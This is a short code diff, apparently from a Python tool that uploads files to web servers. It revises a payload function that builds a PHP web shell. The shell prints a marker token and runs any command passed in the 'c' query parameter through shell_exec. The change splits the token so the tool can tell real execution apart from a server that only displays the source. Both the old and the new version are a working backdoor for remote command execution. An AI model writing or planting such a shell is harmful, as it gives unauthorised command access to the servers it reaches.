@@ -53,9 +53,11 @@ def token() -> str:
 
 
 def payload(tok: str) -> bytes:
-    """Un script qui affiche le jeton, et seulement lui, sauf si on lui donne ?c= ensuite."""
-    marker = f"{MARKER}{tok}"
-    return f'<?php echo "{marker}"; if(isset($_GET["c"])){{echo "|".shell_exec($_GET["c"]);}} ?>'.encode()
+    """
+    Un script qui affiche le jeton, et seulement lui, sauf si on lui donne ?c= ensuite. Le jeton y est en deux
+    morceaux : un serveur qui montre le code source au lieu de l'exécuter n'affiche jamais le jeton entier.
+    """
+    return f'<?php echo "{MARKER}"."{tok}"; if(isset($_GET["c"])){{echo "|".shell_exec($_GET["c"]);}} ?>'.encode()
 
 
 def multipart(field: str, filename: str, content_type: str, content: bytes,
